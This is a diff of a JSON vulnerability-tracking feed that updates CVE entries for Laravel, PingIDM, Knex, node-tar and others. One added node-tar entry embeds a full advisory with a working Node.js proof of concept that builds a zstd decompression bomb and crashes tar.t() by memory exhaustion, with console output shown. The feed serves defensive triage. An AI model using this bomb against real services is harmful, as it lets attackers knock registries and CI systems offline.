@@ -1,5 +1,5 @@
 {
-  "generated_at": "2026-12-05T00:12:51.780017+00:00",
+  "generated_at": "2026-12-05T07:49:38.496477+00:00",
   "items": [
     {
       "id": "CVE-2026-109618",
@@ -13481,7 +13481,7 @@
       "title": "Microsoft Azure API Management Incorrect Authorization Vulnerability",
       "description": "Incorrect authorization in Azure API Management allows an unauthorized attacker to elevate privileges over a network.",
       "published": "2026-12-04T00:19:11.340",
-      "updated": "2026-12-04T20:26:02.720",
+      "updated": "2026-12-05T05:19:30.687",
       "cvss": 9.8,
       "cvss_vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H",
       "severity": "critical",
@@ -27372,7 +27372,7 @@
       "title": "Ping Identity PingIDM Incorrect Permission Assignment for Critical Resource Vulnerability",
       "description": "Incorrect Permission Assignment for Critical Resource vulnerability in PingIDM allows an authenticated user to use policy object validation to execute arbitrary scripts on the IDM server. This could allow a user to gain unauthorized control over the application. New installations of versions 8.1.2, 8.0.3, and 7.5.4 are unaffected by default, but upgrading to one of these versions requires a configuration update.",
       "published": "2026-12-02T21:18:17.430",
-      "updated": "2026-12-04T20:25:14.417",
+      "updated": "2026-12-05T05:19:42.103",
       "cvss": 9.3,
       "cvss_vector": "CVSS:4.0/AV:N/AC:L/AT:N/PR:L/UI:N/VC:H/VI:H/VA:H/SC:H/SI:H/SA:N/E:X/CR:X/IR:X/AR:X/MAV:X/MAC:X/MAT:X/MPR:X/MUI:X/MVC:X/MVI:X/MVA:X/MSC:X/MSI:X/MSA:X/S:X/AU:X/R:X/V:X/RE:X/U:X",
       "severity": "critical",
@@ -27423,7 +27423,7 @@
       "title": "Ping Identity PingIDM Improper Preservation of Permissions Vulnerability",
       "description": "Improper Preservation of Permissions vulnerability in PingIDM allows a lower privileged user to bypass field-level access controls through managed object copying. This could allow a user to obtain elevated privileges or gain unauthorized control over the application.",
       "published": "2026-12-02T21:18:17.590",
-      "updated": "2026-12-04T20:25:30.027",
+      "updated": "2026-12-05T05:19:42.313",
       "cvss": 9.3,
       "cvss_vector": "CVSS:4.0/AV:N/AC:L/AT:N/PR:L/UI:N/VC:H/VI:H/VA:H/SC:H/SI:H/SA:N/E:X/CR:X/IR:X/AR:X/MAV:X/MAC:X/MAT:X/MPR:X/MUI:X/MVC:X/MVI:X/MVA:X/MSC:X/MSI:X/MSA:X/S:X/AU:X/R:X/V:X/RE:X/U:X",
       "severity": "critical",
@@ -75509,6 +75509,57 @@
       "ai_analysis": ""
     },
     {
+      "id": "CVE-2026-137271",
+      "aliases": [],
+      "title": "NEX-Forms <= 9.3.4 - Authenticated (Subscriber+) SQL Injection via 'search_params' Parameter",
+      "description": "The NEX-Forms – Ultimate WordPress Form Builder plugin for WordPress is vulnerable to SQL Injection via the 'search_params' parameter of the get_table_records AJAX action in all versions up to, and including, 9.3.4. This is due to insufficient escaping on the user supplied parameter and lack of sufficient preparation on the existing SQL query — the parameter is JSON-decoded after str_replace() strips every backslash added by esc_sql(), and the resulting array elements are interpolated between backtick identifier delimiters that esc_sql() does not escape, allowing an attacker to break out of the identifier context. This makes it possible for authenticated attackers, with Administrator-level access and above, to append additional SQL queries into already existing queries that can be used to extract sensitive information from the database.",
+      "published": "2026-12-05T07:27:34.545Z",
+      "updated": "2026-12-05T07:27:34.545Z",
+      "cvss": 6.5,
+      "cvss_vector": "CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:N/A:N",
+      "severity": "medium",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "webaways NEX-Forms – Ultimate Forms Plugin for WordPress"
+      ],
+      "references": [
+        "https://www.wordfence.com/threat-intel/vulnerabilities/id/1d63c08d-ca02-491f-a1c1-7e4772fc5418?source=cve",
+        "https://plugins.trac.wordpress.org/browser/nex-forms-express-wp-form-builder/tags/9.3.2/includes/classes/class.dashboard.php#L4370",
+        "https://plugins.trac.wordpress.org/browser/nex-forms-express-wp-form-builder/tags/9.3.2/includes/classes/class.dashboard.php#L4401",
+        "https://plugins.trac.wordpress.org/browser/nex-forms-express-wp-form-builder/tags/9.3.2/includes/classes/class.dashboard.php#L4159",
+        "https://plugins.trac.wordpress.org/browser/nex-forms-express-wp-form-builder/tags/9.3.2/includes/classes/class.dashboard.php#L4222",
+        "https://plugins.trac.wordpress.org/browser/nex-forms-express-wp-form-builder/tags/9.3.2/includes/classes/class.dashboard.php#L1793",
+        "https://plugins.trac.wordpress.org/changeset/3839177/nex-forms-express-wp-form-builder"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "wordpress"
+      ],
+      "match_type": "exact",
+      "tier": 1,
+      "score": 43.0,
+      "level": "medium",
+      "score_breakdown": {
+        "popularity": 30,
+        "cvss": 13.0
+      },
+      "ai_analysis": ""
+    },
+    {
       "id": "CVE-2026-96981",
       "aliases": [],
       "title": "",
@@ -112039,57 +112090,6 @@
       "ai_analysis": ""
     },
     {
-      "id": "CVE-2026-140229",
-      "aliases": [],
-      "title": "node-tar: Denial of service via unbounded memory allocation bypassing maxDecompressionRatio",
-      "description": "node-tar is a tar archive manipulation library for Node.js. Prior to 8.0.0, when node-tar processes compressed attacker-controlled input, node zlib can materialize the inflated output before maxDecompressionRatio is evaluated. The guard therefore observes an allocation after it occurred rather than bounding it, allowing memory exhaustion despite the configured ratio limit. This issue is fixed in version 8.0.0.",
-      "published": "2026-12-01T16:48:35.517Z",
-      "updated": "2026-12-01T23:17:40.060",
-      "cvss": 7.1,
-      "cvss_vector": "CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:P/VC:N/VI:N/VA:H/SC:N/SI:N/SA:N",
-      "severity": "high",
-      "cpes": [],
-      "packages": [],
-      "vendor_products": [
-        "isaacs node-tar"
-      ],
-      "references": [
-        "https://github.com/isaacs/node-tar/security/advisories/GHSA-9239-v992-p74f",
-        "https://github.com/isaacs/node-tar/commit/73b352e0010d6c99794ea7374800816a46d3bdb2",
-        "https://github.com/isaacs/node-tar/commit/da66090c7a44b2140bd4a6343c478a8e411e1aa7",
-        "https://github.com/isaacs/node-tar/releases/tag/v8.0.0"
-      ],
-      "exploit_ref": true,
-      "kev": false,
-      "kev_date_added": "",
-      "ransomware": false,
-      "ssvc_exploitation": "poc",
-      "epss": null,
-      "epss_percentile": null,
-      "x_mentions": null,
-      "sources": [
-        "cve.org",
-        "nvd"
-      ],
-      "category": "vuln",
-      "resolved_at": "",
-      "first_seen": "2026-12-02T11:19:52.905800+00:00",
-      "matched": [
-        "zlib"
-      ],
-      "match_type": "keyword",
-      "tier": 2,
-      "score": 38.2,
-      "level": "medium",
-      "score_breakdown": {
-        "popularity": 14.0,
-        "cvss": 14.2,
-        "unauth_network": 5,
-        "exploit_ref": 5
-      },
-      "ai_analysis": ""
-    },
-    {
       "id": "CVE-2026-135760",
       "aliases": [],
       "title": "External control of a file path vulnerability in Revenera FlexNet Publisher lmadmin",
@@ -112287,63 +112287,6 @@
       "score_breakdown": {
         "popularity": 30,
         "cvss": 8.0,
-        "epss": 0.1
-      },
-      "ai_analysis": ""
-    },
-    {
-      "id": "CVE-2026-142624",
-      "aliases": [
-        "GHSA-f3ph-5p6j-34xr"
-      ],
-      "title": " Laravel: Nested sometimes validation rules skipped when value is __missing__",
-      "description": "Laravel is a web application framework. Prior to 13.43.0 and 12.72.0, When an attribute is nested or uses a wildcard (for example profile.age or items.*.quantity) and is validated with the sometimes rule, submitting the literal string __missing__ as its value causes the attribute to be treated as absent. All of its rules are skipped, the request passes validation, and the unvalidated value is returned by validated(). Applications may then store or process input that did not satisfy the declared rules. Top-level attributes and nested attributes without sometimes are not affected. This issue is fixed in versions 13.43.0 and 12.72.0.",
-      "published": "2026-12-02T23:18:41.620",
-      "updated": "2026-12-03T21:45:22.920",
-      "cvss": 6.5,
-      "cvss_vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:L/A:N",
-      "severity": "medium",
-      "cpes": [],
-      "packages": [
-        "composer:laravel/framework"
-      ],
-      "vendor_products": [],
-      "references": [
-        "https://github.com/laravel/framework/commit/b79483b42b701783decd0b188dafb63697a3b18b",
-        "https://github.com/laravel/framework/commit/ba9e21eb9451bab33741be99239baf8ec4ff94ca",
-        "https://github.com/laravel/framework/pull/62402",
-        "https://github.com/laravel/framework/releases/tag/v12.72.0",
-        "https://github.com/laravel/framework/releases/tag/v13.43.0",
-        "https://github.com/laravel/framework/security/advisories/GHSA-f3ph-5p6j-34xr",
-        "https://github.com/advisories/GHSA-f3ph-5p6j-34xr",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-142624"
-      ],
-      "exploit_ref": false,
-      "kev": false,
-      "kev_date_added": "",
-      "ransomware": false,
-      "ssvc_exploitation": "",
-      "epss": 0.00396,
-      "epss_percentile": 0.3591,
-      "x_mentions": null,
-      "sources": [
-        "nvd",
-        "ghsa"
-      ],
-      "category": "vuln",
-      "resolved_at": "",
-      "first_seen": "2026-12-03T13:52:07.705853+00:00",
-      "matched": [
-        "laravel"
-      ],
-      "match_type": "exact",
-      "tier": 2,
-      "score": 38.1,
-      "level": "medium",
-      "score_breakdown": {
-        "popularity": 20,
-        "cvss": 13.0,
-        "unauth_network": 5,
         "epss": 0.1
       },
       "ai_analysis": ""
@@ -129987,62 +129930,6 @@
       "ai_analysis": ""
     },
     {
-      "id": "CVE-2026-142642",
-      "aliases": [
-        "GHSA-hv67-wfqj-w9xv"
-      ],
-      "title": "Laravel: XSS via unescaped Stringable values in Blade component attribute bag",
-      "description": "Laravel is a web application framework. Prior to 13.43.0 and 12.73.0, Blade component attribute bags did not HTML-escape non-Htmlable object values, such as Illuminate\\Support\\Stringable, passed to ComponentAttributeBag::merge() or prepends(). Applications that place user-controlled Stringable values (for example, the result of request()->string()) into component attributes could allow an attacker to break out of the attribute and inject arbitrary attributes, such as event handlers. This results in cross-site scripting that runs in the origin of the application. This issue is fixed in versions 13.43.0 and 12.73.0.",
-      "published": "2026-12-02T23:18:42.937",
-      "updated": "2026-12-03T21:45:22.920",
-      "cvss": 5.4,
-      "cvss_vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:U/C:L/I:L/A:N",
-      "severity": "medium",
-      "cpes": [],
-      "packages": [
-        "composer:laravel/framework"
-      ],
-      "vendor_products": [],
-      "references": [
-        "https://github.com/laravel/framework/commit/d214178be8144c729f3318b194d474d0ed042db7",
-        "https://github.com/laravel/framework/pull/62503",
-        "https://github.com/laravel/framework/releases/tag/v12.73.0",
-        "https://github.com/laravel/framework/releases/tag/v13.43.0",
-        "https://github.com/laravel/framework/security/advisories/GHSA-hv67-wfqj-w9xv",
-        "https://github.com/advisories/GHSA-hv67-wfqj-w9xv",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-142642"
-      ],
-      "exploit_ref": false,
-      "kev": false,
-      "kev_date_added": "",
-      "ransomware": false,
-      "ssvc_exploitation": "",
-      "epss": 0.00299,
-      "epss_percentile": 0.24342,
-      "x_mentions": null,
-      "sources": [
-        "nvd",
-        "ghsa"
-      ],
-      "category": "vuln",
-      "resolved_at": "",
-      "first_seen": "2026-12-03T13:52:07.705853+00:00",
-      "matched": [
-        "laravel"
-      ],
-      "match_type": "exact",
-      "tier": 2,
-      "score": 35.8,
-      "level": "medium",
-      "score_breakdown": {
-        "popularity": 20,
-        "cvss": 10.8,
-        "unauth_network": 5,
-        "epss": 0.0
-      },
-      "ai_analysis": ""
-    },
-    {
       "id": "CVE-2026-142946",
       "aliases": [],
       "title": "",
@@ -131501,7 +131388,7 @@
       "title": "",
       "description": "Pydantic httpx2 through 2.17.0 contains an unbounded memory allocation vulnerability in LineDecoder that allows malicious servers to exhaust client memory by sending decompressed bodies without newlines. Attackers can return highly compressed gzip, deflate, brotli or zstd responses that inflate roughly 1000 to 1, terminating clients reading via iter_lines() or aiter_lines().",
       "published": "2026-12-02T17:17:46.250",
-      "updated": "2026-12-04T16:38:28.523",
+      "updated": "2026-12-05T05:19:34.130",
       "cvss": 8.2,
       "cvss_vector": "CVSS:4.0/AV:N/AC:H/AT:P/PR:N/UI:N/VC:N/VI:N/VA:H/SC:N/SI:N/SA:N/E:X/CR:X/IR:X/AR:X/MAV:X/MAC:X/MAT:X/MPR:X/MUI:X/MVC:X/MVI:X/MVA:X/MSC:X/MSI:X/MSA:X/S:X/AU:X/R:X/V:X/RE:X/U:X",
       "severity": "high",
@@ -143092,60 +142979,6 @@
       "ai_analysis": ""
     },
     {
-      "id": "CVE-2026-142636",
-      "aliases": [
-        "GHSA-vfxr-r8f8-gfmp"
-      ],
-      "title": "Laravel: Sanctum guard can resolve the lowest-ID user when evaluated inside an eager-loaded Eloquent relation definition",
-      "description": "Laravel is a web application framework. Prior to 12.73.0, When an authenticated user is first resolved while Eloquent is initializing an eager-loaded relation, Eloquent's relation constraints are temporarily disabled. A lazy key-constrained lookup made during that window, such as Sanctum's token owner lookup, runs without its key restriction. The guard can then return the lowest-ID user (often an administrator) instead of the token's owner. This affects applications that call the guard inside a relation definition used with eager loading, for example in optional-authentication routes. A low-privilege token could then read that user's data, and the wrong user remains cached for the rest of the request. Routes where authentication middleware resolves the user first were not affected in testing. This issue is fixed in version 12.73.0.",
-      "published": "2026-12-02T23:18:42.330",
-      "updated": "2026-12-03T21:45:22.920",
-      "cvss": 6.8,
-      "cvss_vector": "CVSS:3.1/AV:N/AC:H/PR:L/UI:N/S:U/C:H/I:H/A:N",
-      "severity": "medium",
-      "cpes": [],
-      "packages": [
-        "composer:laravel/framework"
-      ],
-      "vendor_products": [],
-      "references": [
-        "https://github.com/laravel/framework/commit/6ea0fda8128e36e912e7fde755dac345bde9f5f7",
-        "https://github.com/laravel/framework/pull/62483",
-        "https://github.com/laravel/framework/releases/tag/v12.73.0",
-        "https://github.com/laravel/framework/security/advisories/GHSA-vfxr-r8f8-gfmp",
-        "https://github.com/advisories/GHSA-vfxr-r8f8-gfmp",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-142636"
-      ],
-      "exploit_ref": false,
-      "kev": false,
-      "kev_date_added": "",
-      "ransomware": false,
-      "ssvc_exploitation": "",
-      "epss": 0.00424,
-      "epss_percentile": 0.3869,
-      "x_mentions": null,
-      "sources": [
-        "nvd",
-        "ghsa"
-      ],
-      "category": "vuln",
-      "resolved_at": "",
-      "first_seen": "2026-12-03T13:52:07.705853+00:00",
-      "matched": [
-        "laravel"
-      ],
-      "match_type": "exact",
-      "tier": 2,
-      "score": 33.7,
-      "level": "medium",
-      "score_breakdown": {
-        "popularity": 20,
-        "cvss": 13.6,
-        "epss": 0.1
-      },
-      "ai_analysis": ""
-    },
-    {
       "id": "CVE-2026-125254",
       "aliases": [],
       "title": "",
@@ -145464,6 +145297,61 @@
       "ai_analysis": ""
     },
     {
+      "id": "CVE-2026-140229",
+      "aliases": [
+        "GHSA-9239-v992-p74f"
+      ],
+      "title": "node-tar: Denial of service via unbounded memory allocation bypassing maxDecompressionRatio",
+      "description": "### Summary\n\nThe `maxDecompressionRatio` guard `tar` added for GHSA-23hp-3jrh-7fpw is evaluated *after* node zlib has already materialized the inflated output, so it observes an allocation rather than bounding one. A remote, unauthenticated party who can hand `tar.t()`/`tar.x()` an archive can deny service with 65,608 bytes, at stock settings.\n\n### Details\n\nThe check runs from the decompressor's `'data'` event, which fires once per call to node zlib's *synchronous* `_processChunk` — by then that input chunk's entire inflated output is resident:\n\n```ts\n// src/parse.ts:550-555\nthis[UNZIP].on('data', chunk => {\n  if (this[CHECKDECOMPRESSIONRATIO](chunk)) {\n    this[CONSUMECHUNK](chunk)\n  }\n})\n```\n\nCompressed bytes are credited per `write()`, so the guard's resolution is the *caller's write size*, not the codec's output: a single large write front-loads the whole `inputSize × 1000` budget before the ratio is evaluated even once, and `tar`'s own file-reading helpers write up to 16 MB at a time. The decompressors are built with no `maxOutputLength`, so nothing else caps that chunk.\n\nThe single ratio constant of 1000 was calibrated to DEFLATE's ~1032:1 ceiling. zstd reaches ~32,700:1 and brotli ~1,230,000:1, so on those codecs the expansion completes inside one chunk whatever the write size. zstd requires no caller opt-in — it is auto-sniffed by 4-byte magic whenever `this.zstd !== false`, the default.\n\nA third path needs no decompression. Both parse loops stop at the tar EOF marker; the buffering does not:\n\n```ts\n// src/parse.ts:599-603, 670\nwhile (this[BUFFER] && this[BUFFER].length && !this[SAW_EOF]) { … }\n…\n[BUFFERCONCAT](c: Buffer) {\n  if (c && !this[ABORTED]) {\n    this[BUFFER] = this[BUFFER] ? Buffer.concat([this[BUFFER], c]) : c\n  }\n}\n```\n\nOnce `SAW_EOF` is set, `position` never advances, so every subsequent `write()` appends its chunk with nothing draining it — and `write()`'s return value never reflects `SAW_EOF`, so a piping producer gets no signal to slow down.\n\n### PoC\n\n```js\n// poc.js — from a clean `npm i tar@7.5.22`, driven only through tar's public API.\n// Builds a 65,608-byte zstd archive that expands to 2 GiB, then feeds it to tar.t()\n// at DEFAULT options in 64 KiB writes: no zstd opt-in (it is auto-detected by magic\n// bytes) and no ratio override. The attacker controls only the archive bytes.\nconst fs = require('fs');\nconst z = require('zlib');\nconst tar = require('tar');\n\nfunction buildHeader({ size, name = 'payload' }) {\n  const h = Buffer.alloc(512);\n  h.write(name); h.write('0000644\\0', 100); h.write('0000000\\0', 108); h.write('0000000\\0', 116);\n  h.write(size.toString(8).padStart(11, '0') + '\\0', 124);\n  h.write('00000000000\\0', 136); h.write('        ', 148); h.write('0', 156); h.write('ustar  \\0', 257);\n  let s = 0; for (let i = 0; i < 512; i++) s += h[i];\n  h.write(s.toString(8).padStart(6, '0') + '\\0 ', 148);\n  return h;\n}\n\nconst size = 2 * 1024 * 1024 * 1024;                 // declared entry size: 2 GiB\nconst h = buildHeader({ size });\nconst zc = z.createZstdCompress(), out = fs.createWriteStream('bomb.tar.zst');\nzc.pipe(out); zc.write(h);\nconst CH = Buffer.alloc(1 << 20); let w = 0;\n(function loop() {\n  while (w < size) { w += CH.length; if (!zc.write(CH)) { zc.once('drain', loop); return; } }\n  zc.write(Buffer.alloc(1024)); zc.end();\n  out.on('finish', run);\n})();\n\nfunction run() {\n  console.log('archive built:', fs.statSync('bomb.tar.zst').size, 'bytes; parsing...');\n  const p = tar.t({ onentry: () => {} });            // stock options\n  const b = fs.readFileSync('bomb.tar.zst');\n  for (let i = 0; i < b.length; i += 65536) p.write(b.subarray(i, i + 65536));\n  p.end();\n}\n```\n\n```console\n## The node process prints one line and then dies mid-parse; the exit status and the\n## OOM flag below come from the container runtime, not from the script.\n\n$ npm i tar@7.5.22\n$ docker run --name tar-poc --network none --memory 512m --memory-swap 512m -v \"$PWD:/w\" -w /w node:22 node poc.js\narchive built: 65608 bytes; parsing...\n$ echo \"exit=$?\"\nexit=137\n$ docker inspect tar-poc --format '{{.State.OOMKilled}}'\ntrue\n\n## The archive is written before parsing starts, so it survives the kill:\n$ ls -l bomb.tar.zst\n-rw-r--r--  65608  bomb.tar.zst        # 65,608 bytes in, 2 GiB declared - ratio ~32,736:1\n\n## No \"max decompression ratio exceeded\" error precedes the kill, though that ratio is\n## ~32,736:1 against the default 1000:1 limit. 64 KiB input writes do not help: one zstd\n## frame expands past the cap inside a single synchronous _processChunk.\n```\n\n### Impact\n\nA remote, unauthenticated attacker who can get any service to run `tar.t()`/`tar.x()` on a supplied archive — registries, CI runners, artifact and backup services — denies service with a 65,608-byte zstd archive at default settings. The attacker sizes the allocation — the entry header declares it — so under a memory limit it is an immediate OOM kill, and without one, host-wide memory pressure.",
+      "published": "2026-12-05T00:16:01Z",
+      "updated": "2026-12-05T00:16:04Z",
+      "cvss": 7.1,
+      "cvss_vector": "CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:P/VC:N/VI:N/VA:H/SC:N/SI:N/SA:N",
+      "severity": "high",
+      "cpes": [],
+      "packages": [
+        "npm:tar"
+      ],
+      "vendor_products": [],
+      "references": [
+        "https://github.com/advisories/GHSA-9239-v992-p74f",
+        "https://github.com/isaacs/node-tar/security/advisories/GHSA-9239-v992-p74f",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-140229",
+        "https://github.com/isaacs/node-tar/commit/73b352e0010d6c99794ea7374800816a46d3bdb2",
+        "https://github.com/isaacs/node-tar/commit/da66090c7a44b2140bd4a6343c478a8e411e1aa7",
+        "https://github.com/isaacs/node-tar/releases/tag/v8.0.0"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": 0.008,
+      "epss_percentile": 0.57905,
+      "x_mentions": null,
+      "sources": [
+        "ghsa"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-02T11:19:52.905800+00:00",
+      "matched": [
+        "zlib",
+        "zstd"
+      ],
+      "match_type": "keyword",
+      "tier": 2,
+      "score": 33.3,
+      "level": "medium",
+      "score_breakdown": {
+        "popularity": 14.0,
+        "cvss": 14.2,
+        "unauth_network": 5,
+        "epss": 0.1
+      },
+      "ai_analysis": ""
+    },
+    {
       "id": "CVE-2026-0320",
       "aliases": [],
       "title": "",
@@ -147172,6 +147060,56 @@
         "cvss": 13.2,
         "rce": 5,
         "epss": 0.2
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-142624",
+      "aliases": [],
+      "title": "",
+      "description": "Laravel is a web application framework. Prior to 13.43.0 and 12.72.0, When an attribute is nested or uses a wildcard (for example profile.age or items.*.quantity) and is validated with the sometimes rule, submitting the literal string __missing__ as its value causes the attribute to be treated as absent. All of its rules are skipped, the request passes validation, and the unvalidated value is returned by validated(). Applications may then store or process input that did not satisfy the declared rules. Top-level attributes and nested attributes without sometimes are not affected. This issue is fixed in versions 13.43.0 and 12.72.0.",
+      "published": "2026-12-02T23:18:41.620",
+      "updated": "2026-12-05T05:19:40.177",
+      "cvss": 6.5,
+      "cvss_vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:L/A:N",
+      "severity": "medium",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [],
+      "references": [
+        "https://github.com/laravel/framework/commit/b79483b42b701783decd0b188dafb63697a3b18b",
+        "https://github.com/laravel/framework/commit/ba9e21eb9451bab33741be99239baf8ec4ff94ca",
+        "https://github.com/laravel/framework/pull/62402",
+        "https://github.com/laravel/framework/releases/tag/v12.72.0",
+        "https://github.com/laravel/framework/releases/tag/v13.43.0",
+        "https://github.com/laravel/framework/security/advisories/GHSA-f3ph-5p6j-34xr"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": 0.00396,
+      "epss_percentile": 0.35872,
+      "x_mentions": null,
+      "sources": [
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-03T13:52:07.705853+00:00",
+      "matched": [
+        "laravel"
+      ],
+      "match_type": "keyword",
+      "tier": 2,
+      "score": 32.1,
+      "level": "medium",
+      "score_breakdown": {
+        "popularity": 14.0,
+        "cvss": 13.0,
+        "unauth_network": 5,
+        "epss": 0.1
       },
       "ai_analysis": ""
     },
@@ -154057,42 +153995,35 @@
       "ai_analysis": ""
     },
     {
-      "id": "CVE-2026-142648",
-      "aliases": [
-        "GHSA-gvpq-g4gw-8p4x"
-      ],
-      "title": "Laravel: Storage Signed URL Mode Confusion",
-      "description": "Laravel is a web application framework. Prior to 13.26.0 and 12.67.0, A temporary signed read URL for a private local-storage object can be replayed as a PUT upload to the same URL path. The route signature authenticates only the URL and query string, while the read/write mode is determined later from request input. This vulnerability allows to overwrite files using a read-only temporary signed URL. This issue is fixed in versions 13.26.0 and 12.67.0.",
-      "published": "2026-12-03T00:18:07.447",
-      "updated": "2026-12-03T21:45:22.920",
-      "cvss": 4.9,
-      "cvss_vector": "CVSS:3.1/AV:N/AC:L/PR:H/UI:N/S:U/C:N/I:H/A:N",
+      "id": "CVE-2026-142642",
+      "aliases": [],
+      "title": "",
+      "description": "Laravel is a web application framework. Prior to 13.43.0 and 12.73.0, Blade component attribute bags did not HTML-escape non-Htmlable object values, such as Illuminate\\Support\\Stringable, passed to ComponentAttributeBag::merge() or prepends(). Applications that place user-controlled Stringable values (for example, the result of request()->string()) into component attributes could allow an attacker to break out of the attribute and inject arbitrary attributes, such as event handlers. This results in cross-site scripting that runs in the origin of the application. This issue is fixed in versions 13.43.0 and 12.73.0.",
+      "published": "2026-12-02T23:18:42.937",
+      "updated": "2026-12-05T05:19:40.550",
+      "cvss": 5.4,
+      "cvss_vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:U/C:L/I:L/A:N",
       "severity": "medium",
       "cpes": [],
-      "packages": [
-        "composer:laravel/framework"
-      ],
+      "packages": [],
       "vendor_products": [],
       "references": [
-        "https://github.com/laravel/framework/commit/2d3d4655f4bba6da039d6a3467c16dc89369c0c2",
-        "https://github.com/laravel/framework/pull/61145",
-        "https://github.com/laravel/framework/releases/tag/v12.67.0",
-        "https://github.com/laravel/framework/releases/tag/v13.26.0",
-        "https://github.com/laravel/framework/security/advisories/GHSA-gvpq-g4gw-8p4x",
-        "https://github.com/advisories/GHSA-gvpq-g4gw-8p4x",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-142648"
+        "https://github.com/laravel/framework/commit/d214178be8144c729f3318b194d474d0ed042db7",
+        "https://github.com/laravel/framework/pull/62503",
+        "https://github.com/laravel/framework/releases/tag/v12.73.0",
+        "https://github.com/laravel/framework/releases/tag/v13.43.0",
+        "https://github.com/laravel/framework/security/advisories/GHSA-hv67-wfqj-w9xv"
       ],
       "exploit_ref": false,
       "kev": false,
       "kev_date_added": "",
       "ransomware": false,
       "ssvc_exploitation": "",
-      "epss": 0.00467,
-      "epss_percentile": 0.42149,
+      "epss": 0.00299,
+      "epss_percentile": 0.24293,
       "x_mentions": null,
       "sources": [
-        "nvd",
-        "ghsa"
+        "nvd"
       ],
       "category": "vuln",
       "resolved_at": "",
@@ -154100,14 +154031,15 @@
       "matched": [
         "laravel"
       ],
-      "match_type": "exact",
+      "match_type": "keyword",
       "tier": 2,
-      "score": 29.9,
+      "score": 29.8,
       "level": "low",
       "score_breakdown": {
-        "popularity": 20,
-        "cvss": 9.8,
-        "epss": 0.1
+        "popularity": 14.0,
+        "cvss": 10.8,
+        "unauth_network": 5,
+        "epss": 0.0
       },
       "ai_analysis": ""
     },
@@ -157526,7 +157458,7 @@
       "title": "",
       "description": "Knex through 3.3.0 contains an sql injection vulnerability that allows attackers to inject SQL into DDL statements by supplying enum values containing single quotes to the enu() column method. Attackers can terminate the literal to neutralize SQLite CHECK constraints or execute stacked statements like DROP TABLE on PostgreSQL with the database connection's privileges.",
       "published": "2026-12-02T17:17:40.050",
-      "updated": "2026-12-04T16:29:40.940",
+      "updated": "2026-12-05T05:19:32.347",
       "cvss": 7.7,
       "cvss_vector": "CVSS:4.0/AV:N/AC:H/AT:P/PR:L/UI:N/VC:H/VI:H/VA:H/SC:N/SI:N/SA:N/E:X/CR:X/IR:X/AR:X/MAV:X/MAC:X/MAT:X/MPR:X/MUI:X/MVC:X/MVI:X/MVA:X/MSC:X/MSI:X/MSA:X/S:X/AU:X/R:X/V:X/RE:X/U:X",
       "severity": "high",
@@ -160989,6 +160921,53 @@
         "popularity": 14.0,
         "cvss": 13.8,
         "epss": 0.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-142636",
+      "aliases": [],
+      "title": "",
+      "description": "Laravel is a web application framework. Prior to 12.73.0, When an authenticated user is first resolved while Eloquent is initializing an eager-loaded relation, Eloquent's relation constraints are temporarily disabled. A lazy key-constrained lookup made during that window, such as Sanctum's token owner lookup, runs without its key restriction. The guard can then return the lowest-ID user (often an administrator) instead of the token's owner. This affects applications that call the guard inside a relation definition used with eager loading, for example in optional-authentication routes. A low-privilege token could then read that user's data, and the wrong user remains cached for the rest of the request. Routes where authentication middleware resolves the user first were not affected in testing. This issue is fixed in version 12.73.0.",
+      "published": "2026-12-02T23:18:42.330",
+      "updated": "2026-12-05T05:19:40.370",
+      "cvss": 6.8,
+      "cvss_vector": "CVSS:3.1/AV:N/AC:H/PR:L/UI:N/S:U/C:H/I:H/A:N",
+      "severity": "medium",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [],
+      "references": [
+        "https://github.com/laravel/framework/commit/6ea0fda8128e36e912e7fde755dac345bde9f5f7",
+        "https://github.com/laravel/framework/pull/62483",
+        "https://github.com/laravel/framework/releases/tag/v12.73.0",
+        "https://github.com/laravel/framework/security/advisories/GHSA-vfxr-r8f8-gfmp"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": 0.00424,
+      "epss_percentile": 0.38651,
+      "x_mentions": null,
+      "sources": [
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-03T13:52:07.705853+00:00",
+      "matched": [
+        "laravel"
+      ],
+      "match_type": "keyword",
+      "tier": 2,
+      "score": 27.7,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 14.0,
+        "cvss": 13.6,
+        "epss": 0.1
       },
       "ai_analysis": ""
     },
@@ -165152,7 +165131,7 @@
       "title": "",
